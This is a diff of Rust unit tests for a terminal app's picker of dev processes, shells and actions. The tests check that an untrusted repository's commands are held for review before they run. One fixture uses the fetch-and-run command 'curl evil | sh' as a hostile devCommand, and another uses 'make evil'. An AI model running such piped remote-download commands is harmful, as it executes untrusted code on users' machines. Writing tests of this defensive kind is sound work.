             let seen = connect(&mut app, |message| match message["type"].as_str() {
@@ -1420,9 +1638,15 @@ mod tests {
                     "content": "", "live": true, "sessionId": "a", "workspace": "/repo",
                     "processes": [{"name": "api", "content": "", "live": true}, {"name": "web", "content": "", "live": false}],
                 })),
+                Some("project-info") => Ok(project_info(
+                    json!({"devCommand": {"api": "python3 main.py", "web": "npm run dev"}}),
+                    json!({"devCommand": {"api": "python3 main.py", "web": "npm run dev"}}),
+                    true,
+                    false,
+                )),
                 _ => Ok(json!({})),
             });
-            open_with(&mut app, with_processes(), Some("a"));
+            open_kind(&mut app, with_processes(), Some("a"), RunListKind::DevProcesses);
             app.panes.dev = serde_json::from_value(json!({
                 "content": "", "live": true, "sessionId": "a",
                 "processes": [{"name": "api", "content": "", "live": true}, {"name": "web", "content": "", "live": false}],
@@ -1436,23 +1660,21 @@ mod tests {
                     .collect::<Vec<_>>(),
                 [("api", true), ("web", false)]
             );
+            let project = with_processes();
             let text = shown(&render(
                 &ActionPickerPaneProps {
-                    project: Some(&with_processes()),
-                    running: None,
-                    dev: Some(DevRow { running: true }),
+                    kind: RunListKind::DevProcesses,
                     processes: &processes,
-                    shells: &[],
-                    selected_index: 1,
+                    ..actions(&project)
                 },
                 100,
                 20,
             ));
-            assert!(text.contains("Dev          api + web"), "{text}");
-            assert!(text.contains("enter show api • x stop api • esc cancel"), "{text}");
+            assert!(text.contains("Dev processes") && text.contains("❯ api"), "{text}");
+            assert!(!text.contains("build"), "{text}");
+            assert!(text.contains("enter show api • x stop api • esc close"), "{text}");
 
-            // Rows: Dev, api, web, build. x on the running api asks for a second x, which stops it alone.
-            handle_pick_action(&mut app, &Input::text("j"));
+            // Rows: api, web. x on the running api asks for a second x, which stops it alone.
             handle_pick_action(&mut app, &Input::text("x"));
             assert_eq!(app.messages.status_message.as_deref(), Some("x again stops api"));
             handle_pick_action(&mut app, &Input::text("x"));
@@ -1463,70 +1685,81 @@ mod tests {
             assert_eq!(app.browse.active_tab, RightPaneTab::Dev);
             assert_eq!(app.panes.dev_process.as_deref(), Some("api"));
             app.set_mode(Mode::PickAction);
-            // Enter on web (not running) starts it alone and shows the Dev tab.
+            // Enter on web (not running) starts it alone, once its config is read, and shows the Dev tab.
             handle_pick_action(&mut app, &Input::text("j"));
             handle_pick_action(&mut app, &enter());
             settle(&mut app, &mut rx).await;
             assert_eq!(app.browse.active_tab, RightPaneTab::Dev);
             assert_eq!(app.panes.dev_process.as_deref(), Some("web"));
             let seen = seen.borrow();
-            let sent: Vec<(Option<&str>, Option<&str>, Option<bool>)> = seen
+            let sent: Vec<(Option<&str>, Option<&str>)> = seen
                 .iter()
                 .filter(|message| matches!(message["type"].as_str(), Some("start-dev" | "stop-dev")))
-                .map(|message| {
-                    (
-                        message["type"].as_str(),
-                        message["process"].as_str(),
-                        message.get("restart").and_then(Value::as_bool),
-                    )
-                })
+                .map(|message| (message["type"].as_str(), message["process"].as_str()))
                 .collect();
             assert_eq!(
                 sent,
-                [
-                    (Some("stop-dev"), Some("api"), None),
-                    (Some("start-dev"), Some("web"), None)
-                ]
+                [(Some("stop-dev"), Some("api")), (Some("start-dev"), Some("web"))]
             );
         });
     }
 
     #[test]
-    fn the_shell_row_comes_last_and_says_what_a_restart_stops() {
+    fn starting_a_process_from_an_untrusted_dev_command_is_reviewed_first() {
+        local(async {
+            let (mut app, mut rx) = picker_app();
+            // Your global settings name the process; the repository's own devCommand is not trusted yet.
+            let processes = json!({"api": "python3 main.py"});
+            let repo = json!({"devCommand": {"api": "curl evil | sh"}});
+            let info = project_info(repo.clone(), json!({"devCommand": processes}), false, true);
+            let untrusted = project(repo, json!({"devCommand": processes}), false, true);
+            let seen = connect(&mut app, move |message| match message["type"].as_str() {
+                Some("project-info") => Ok(info.clone()),
+                _ => Ok(json!({})),
+            });
+            open_kind(&mut app, untrusted, Some("a"), RunListKind::DevProcesses);
+            app.panes.dev = serde_json::from_value(json!({
+                "content": "", "live": false, "sessionId": "a",
+                "processes": [{"name": "api", "content": "", "live": false}],
+            }))
+            .unwrap();
+            handle_pick_action(&mut app, &enter());
+            settle(&mut app, &mut rx).await;
+            assert_eq!(
+                app.mode,
+                Mode::ReviewProject,
+                "{:?} {:?}",
+                app.messages.error,
+                seen.borrow()
+            );
+            assert!(seen.borrow().iter().all(|message| message["type"] != "start-dev"));
+            // Esc goes back to the list.
+            crate::app::modes::review::handle_review_project(&mut app, &pressed(|key| key.escape = true));
+            assert_eq!(app.mode, Mode::PickAction);
+        });
+    }
+
+    #[test]
+    fn the_shells_list_says_what_a_restart_stops() {
         let project = trusted();
         let props = ActionPickerPaneProps {
-            project: Some(&project),
-            running: None,
-            dev: Some(DevRow { running: true }),
-            processes: &[],
-            shells: &[],
-            selected_index: 3,
+            kind: RunListKind::Shells,
+            ..actions(&project)
         };
         let text = shown(&render(&props, 100, 24));
         assert!(
-            text.contains("lint         make lint ❯ Shell        the worktree's shell · x restarts it + New shell"),
+            text.contains("Shells") && text.contains("❯ Shell") && text.contains("+ New shell"),
             "{text}"
         );
+        assert!(!text.contains("build"), "{text}");
         assert!(text.contains(
             "Enter shows it. x twice stops the shell and everything running in it, then starts a fresh one. Anything that ignores the hangup is killed 2 s later."
         ));
         assert!(text.contains("Dev and actions keep running."));
-        assert!(text.contains("enter show the shell • x restart the shell • esc cancel"));
-        let record: ActionRecord = serde_json::from_value(action_record(true)).unwrap_or_default();
-        let text = shown(&render(
-            &ActionPickerPaneProps {
-                running: Some(&record),
-                ..props
-            },
-            100,
-            24,
-        ));
-        // An action still running is named; x on its row stops it (x here acts on the shell).
-        assert!(text.contains("build is still running in this worktree: x twice on its row stops it."));
-        assert!(text.contains("enter show the shell • x restart the shell • esc cancel"));
-        // Without a workspace there is no shell to restart.
-        let text = shown(&render(&ActionPickerPaneProps { dev: None, ..props }, 100, 24));
-        assert!(!text.contains("Shell"), "{text}");
+        assert!(
+            text.contains("enter show the shell • x restart the shell • esc close"),
+            "{text}"
+        );
     }
 
     #[test]
@@ -1543,8 +1776,8 @@ mod tests {
                 Some("close-terminal") => Ok(one.clone()),
                 other => Err(format!("unexpected {other:?}")),
             });
-            open_with(&mut app, trusted(), Some("a"));
-            // Dev, build, lint, Shell, + New shell.
+            open_kind(&mut app, trusted(), Some("a"), RunListKind::Shells);
+            // Shell, + New shell.
             handle_pick_action(&mut app, &Input::text("G"));
             handle_pick_action(&mut app, &enter());
             settle(&mut app, &mut rx).await;
@@ -1563,22 +1796,21 @@ mod tests {
                 [(0, "Shell 1"), (5, "Shell 2")]
             );
             // Its row says x closes it; x twice does.
+            let project = trusted();
             let props = ActionPickerPaneProps {
-                project: Some(&trusted()),
-                running: None,
-                dev: Some(DevRow { running: false }),
-                processes: &[],
+                kind: RunListKind::Shells,
                 shells: &shells,
-                selected_index: 4,
+                selected_index: 1,
+                ..actions(&project)
             };
             let text = shown(&render(&props, 100, 24));
             assert!(text.contains("Shell 2      x closes it"), "{text}");
             assert!(
-                text.contains("enter show shell 2 • x close shell 2 • esc cancel"),
+                text.contains("enter show shell 2 • x close shell 2 • esc close"),
                 "{text}"
             );
             app.set_mode(Mode::PickAction);
-            app.action_picker.action_index = 4;
+            app.action_picker.action_index = 1;
             handle_pick_action(&mut app, &Input::text("x"));
             assert_eq!(app.messages.status_message.as_deref(), Some("x again closes shell 2"));
             handle_pick_action(&mut app, &Input::text("x"));
@@ -1602,13 +1834,11 @@ mod tests {
                 label: format!("Shell {}", index + 1),
             })
             .collect();
+        let project = trusted();
         let props = ActionPickerPaneProps {
-            project: Some(&trusted()),
-            running: None,
-            dev: Some(DevRow { running: false }),
-            processes: &[],
+            kind: RunListKind::Shells,
             shells: &shells,
-            selected_index: 0,
+            ..actions(&project)
         };
         assert!(!shown(&render(&props, 100, 30)).contains("New shell"));
     }
@@ -1623,11 +1853,8 @@ mod tests {
                 })),
                 other => Err(format!("unexpected {other:?}")),
             });
-            open_with(&mut app, trusted(), Some("a"));
-            app.panes.terminal_view = TerminalView::Action;
-            // Dev, build, lint, Shell, + New shell. Enter on the shell shows it and sends nothing.
-            handle_pick_action(&mut app, &Input::text("G"));
-            handle_pick_action(&mut app, &Input::text("k"));
+            open_kind(&mut app, trusted(), Some("a"), RunListKind::Shells);
+            // Shell, + New shell. Enter on the shell shows it and sends nothing.
             handle_pick_action(&mut app, &enter());
             assert_eq!(
                 (app.mode, app.browse.active_tab),
@@ -1637,7 +1864,6 @@ mod tests {
             assert!(seen.borrow().is_empty() && !app.messages.busy);
             // x twice restarts it.
             app.set_mode(Mode::PickAction);
-            app.panes.terminal_view = TerminalView::Action;
             handle_pick_action(&mut app, &Input::text("x"));
             assert!(seen.borrow().is_empty() && !app.messages.busy);
             assert_eq!(
@@ -1666,13 +1892,13 @@ mod tests {
     }
 
     #[test]
-    fn a_failed_shell_restart_reports_and_stays_on_the_list() {
+    fn a_failed_new_shell_reports_and_stays_on_the_list() {
         local(async {
             let (mut app, mut rx) = picker_app();
             let _seen = connect(&mut app, |_| {
                 Err("Terminal is unavailable: its worktree was deleted".to_owned())
             });
-            open_with(&mut app, trusted(), Some("a"));
+            open_kind(&mut app, trusted(), Some("a"), RunListKind::Shells);
             handle_pick_action(&mut app, &Input::text("G"));
             handle_pick_action(&mut app, &enter());
             settle(&mut app, &mut rx).await;
@@ -1690,7 +1916,6 @@ mod tests {
             let (mut app, mut rx) = picker_app();
             let _seen = connect(&mut app, |_| Err("another action is running".to_owned()));
             open_with(&mut app, trusted(), Some("a"));
-            handle_pick_action(&mut app, &Input::text("j"));
             handle_pick_action(&mut app, &enter());
             settle(&mut app, &mut rx).await;
             assert_eq!(app.messages.error.as_deref(), Some("another action is running"));
@@ -1700,7 +1925,7 @@ mod tests {
             app.set_mode(Mode::Help);
             settle(&mut app, &mut rx).await;
             assert_eq!(app.mode, Mode::Help);
-            assert_eq!(app.browse.active_tab, RightPaneTab::Terminal);
+            assert!(app.panes.action.live);
         });
     }
 
@@ -1709,7 +1934,6 @@ mod tests {
         local(async {
             let (mut app, _rx) = picker_app();
             open_with(&mut app, trusted(), Some("a"));
-            handle_pick_action(&mut app, &Input::text("j"));
             handle_pick_action(&mut app, &enter());
             assert_eq!(
                 app.messages.error.as_deref(),
@@ -1718,7 +1942,6 @@ mod tests {
             app.messages.error = None;
             let _seen = connect(&mut app, watch_and_run_daemon);
             open_with(&mut app, trusted(), None);
-            // Without a session there is no Dev row: row 0 is build.
             handle_pick_action(&mut app, &enter());
             assert_eq!(
                 app.messages.error.as_deref(),
@@ -1734,8 +1957,7 @@ mod tests {
             let (mut app, mut rx) = picker_app();
             let seen = connect(&mut app, watch_and_run_daemon);
             open_with(&mut app, trusted(), Some("a"));
-            // Nothing running: x on a plain action row says so and sends nothing.
-            handle_pick_action(&mut app, &Input::text("j"));
+            // Nothing running: x on an action row says so and sends nothing.
             handle_pick_action(&mut app, &Input::text("x"));
             assert!(seen.borrow().is_empty() && !app.messages.busy);
             assert_eq!(app.messages.status_message.as_deref(), Some("Nothing runs on this row"));
@@ -1753,15 +1975,13 @@ mod tests {
             assert_eq!(app.messages.status_message.as_deref(), Some("Stopped build"));
             assert_eq!(app.mode, Mode::PickAction);
             assert_eq!(seen.borrow()[0]["type"], "stop-action");
-            // Only its own row stops it: x on the Dev row (Dev stopped) or on lint sends nothing.
-            for row in [0, 2] {
-                app.action_picker.action_index = row;
-                handle_pick_action(&mut app, &Input::text("x"));
-                handle_pick_action(&mut app, &Input::text("x"));
-            }
+            // Only its own row stops it: x on lint sends nothing.
+            app.action_picker.action_index = 1;
+            handle_pick_action(&mut app, &Input::text("x"));
+            handle_pick_action(&mut app, &Input::text("x"));
             assert_eq!(seen.borrow().len(), 1);
             // An action of another session is not stopped from here.
-            app.action_picker.action_index = 1;
+            app.action_picker.action_index = 0;
             app.panes.action.session_id = Some("other".to_owned());
             handle_pick_action(&mut app, &Input::text("x"));
             handle_pick_action(&mut app, &Input::text("x"));
@@ -1776,7 +1996,6 @@ mod tests {
             let _seen = connect(&mut app, |_| Err("could not stop".to_owned()));
             open_with(&mut app, trusted(), Some("a"));
             app.panes.action = serde_json::from_value(action_record(true)).unwrap_or_default();
-            app.action_picker.action_index = 1;
             handle_pick_action(&mut app, &Input::text("x"));
             handle_pick_action(&mut app, &Input::text("x"));
             settle(&mut app, &mut rx).await;
@@ -1813,7 +2032,6 @@ mod tests {
             let (mut app, mut rx) = picker_app();
             let seen = connect(&mut app, untrusted_daemon);
             open_with(&mut app, untrusted_with_fallback(), Some("a"));
-            handle_pick_action(&mut app, &Input::text("j"));
             handle_pick_action(&mut app, &enter());
             settle(&mut app, &mut rx).await;
             assert_eq!(app.mode, Mode::ReviewProject);
@@ -1839,19 +2057,17 @@ mod tests {
     }
 
     #[test]
-    fn s_on_the_review_runs_the_global_action_anyway() {
+    fn s_on_the_review_runs_the_global_action_anyway_back_on_the_list() {
         local(async {
             let (mut app, mut rx) = picker_app();
             let seen = connect(&mut app, untrusted_daemon);
             open_with(&mut app, untrusted_with_fallback(), Some("a"));
-            handle_pick_action(&mut app, &Input::text("j"));
             handle_pick_action(&mut app, &enter());
             settle(&mut app, &mut rx).await;
             crate::app::modes::review::handle_review_project(&mut app, &Input::text("s"));
             settle(&mut app, &mut rx).await;
-            assert_eq!(app.browse.active_tab, RightPaneTab::Terminal);
-            assert_eq!(app.panes.terminal_view, TerminalView::Action);
-            assert_eq!(app.mode, Mode::Browse);
+            assert_eq!(app.mode, Mode::PickAction);
+            assert!(app.panes.action.live);
             let ran: Vec<Value> = seen
                 .borrow()
                 .iter()
@@ -1877,8 +2093,6 @@ mod tests {
                 _ => Ok(action_record(true)),
             });
             open_with(&mut app, untrusted(), Some("a"));
-            // Dev, then test.
-            handle_pick_action(&mut app, &Input::text("j"));
             handle_pick_action(&mut app, &enter());
             settle(&mut app, &mut rx).await;
             let review = app.review.review.clone().unwrap_or_else(|| panic!("no review"));
@@ -1919,7 +2133,6 @@ mod tests {
             });
             let project = project(json!({"actions": {"build": "make evil"}}), json!({}), false, true);
             open_with(&mut app, project, Some("a"));
-            handle_pick_action(&mut app, &Input::text("j"));
             handle_pick_action(&mut app, &enter());
             settle(&mut app, &mut rx).await;
             assert_eq!(app.mode, Mode::ReviewProject);
@@ -1935,7 +2148,7 @@ mod tests {
                 app.messages.status_message.as_deref(),
                 Some("Repository configuration trusted")
             );
-            assert_eq!(app.mode, Mode::Browse);
+            assert_eq!(app.mode, Mode::PickAction);
         });
     }
 }
